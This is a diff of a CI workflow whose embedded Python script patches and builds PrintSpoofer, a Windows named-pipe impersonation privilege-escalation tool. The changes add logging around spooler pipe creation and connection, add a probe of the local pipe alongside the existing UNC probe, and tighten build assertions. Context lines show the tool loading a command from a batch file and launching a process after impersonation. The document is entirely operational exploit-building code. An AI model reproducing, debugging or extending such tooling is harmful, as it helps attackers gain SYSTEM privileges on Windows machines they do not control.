@@ -144,6 +144,25 @@ jobs:
                         '\tif (!g_pwszCommandLine) LoadBatchCmd(&g_pwszCommandLine);\n\n'
                         '\tif (!g_pwszCommandLine)', 1)
 
+          s = s.replace('if (!(hSpoolPipe = CreateSpoolNamedPipe(pwszPipeName)))',
+                        'hSpoolPipe = CreateSpoolNamedPipe(pwszPipeName);\n'
+                        '\tPlog(L"create pipe handle=%p err=%lu name=%s", hSpoolPipe, GetLastError(), pwszPipeName);\n'
+                        '\tif (!hSpoolPipe)', 1)
+
+          s = s.replace('if (!(hSpoolPipeEvent = ConnectSpoolNamedPipe(hSpoolPipe)))',
+                        'hSpoolPipeEvent = ConnectSpoolNamedPipe(hSpoolPipe);\n'
+                        '\tPlog(L"connect event=%p err=%lu", hSpoolPipeEvent, GetLastError());\n'
+                        '\tif (!hSpoolPipeEvent)', 1)
+
+          s = s.replace('wprintf(L"InitializeSecurityDescriptor() failed. Error: %d\\n", GetLastError());',
+                        'Plog(L"InitSD failed %lu", GetLastError());\n\t\twprintf(L"InitializeSecurityDescriptor() failed. Error: %d\\n", GetLastError());', 1)
+
+          s = s.replace('wprintf(L"ConvertStringSecurityDescriptorToSecurityDescriptor() failed. Error: %d\\n", GetLastError());',
+                        'Plog(L"ConvertSDDL failed %lu", GetLastError());\n\t\twprintf(L"ConvertStringSecurityDescriptorToSecurityDescriptor() failed. Error: %d\\n", GetLastError());', 1)
+
+          s = s.replace('wprintf(L"CreateNamedPipe() failed. Error: %d\\n", GetLastError());',
+                        'Plog(L"CreateNamedPipe failed %lu fullname=%s", GetLastError(), pwszPipeFullname);\n\t\twprintf(L"CreateNamedPipe() failed. Error: %d\\n", GetLastError());', 1)
+
           s = s.replace(
               r'StringCchPrintf(pwszCaptureServer, MAX_PATH, L"\\\\%ws/pipe/%ws", pwszComputerName, pwszPipeName);',
               r'StringCchPrintf(pwszCaptureServer, MAX_PATH, L"\\\\%ws/pipe/%ws", pwszComputerName, pwszPipeName);'
@@ -164,9 +183,14 @@ jobs:
                    '\t\t\tWCHAR wszP[MAX_PATH] = { 0 };\n'
                    '\t\t\tStringCchPrintf(wszP, MAX_PATH, L"\\\\\\\\%ws/pipe/%ws\\\\pipe\\\\spoolss", wszCn, pwszPipeName);\n'
                    '\t\t\tHANDLE hp = CreateFileW(wszP, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
-                   '\t\t\tPlog(L"probe %s handle=%p err=%lu", wszP, hp, GetLastError());\n'
+                   '\t\t\tPlog(L"probe unc %s handle=%p err=%lu", wszP, hp, GetLastError());\n'
                    '\t\t\tif (hp != INVALID_HANDLE_VALUE) CloseHandle(hp);\n'
                    '\t\t}\n'
+                   '\t\tWCHAR wszL[MAX_PATH] = { 0 };\n'
+                   '\t\tStringCchPrintf(wszL, MAX_PATH, L"\\\\\\\\.\\\\pipe\\\\%ws\\\\pipe\\\\spoolss", pwszPipeName);\n'
+                   '\t\tHANDLE hl = CreateFileW(wszL, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
+                   '\t\tPlog(L"probe local %s handle=%p err=%lu", wszL, hl, GetLastError());\n'
+                   '\t\tif (hl != INVALID_HANDLE_VALUE) CloseHandle(hl);\n'
                    '\t}\n')
           s = s.replace('dwWait = WaitForSingleObject(hSpoolPipeEvent, 5000);', probe, 1)
 
@@ -185,9 +209,12 @@ jobs:
           assert s.count('LoadBatchCmd') == 2
           assert 'names: target=' in s
           assert 'wait result=' in s
-          assert 'probe %s handle=' in s
+          assert 'probe unc ' in s
+          assert 'probe local ' in s
+          assert 'create pipe handle=' in s
+          assert 'connect event=' in s
+          assert 'CreateNamedPipe failed' in s
           assert 'wmain done' in s
-          assert 'impersonate failed' in s
           assert 'createproc ok' in s
           assert s.count('Plog(L"rpc enter")') == 1
           assert s.count('Plog(L"rpc exit")') == 1
@@ -195,7 +222,7 @@ jobs:
           PYEOF
           python patch.py
           grep -c FixUnwind PrintSpoofer/PrintSpoofer.cpp
-          grep -c 'probe %s handle=' PrintSpoofer/PrintSpoofer.cpp
+          grep -c 'probe local' PrintSpoofer/PrintSpoofer.cpp
 
       - name: CRT define
         shell: bash
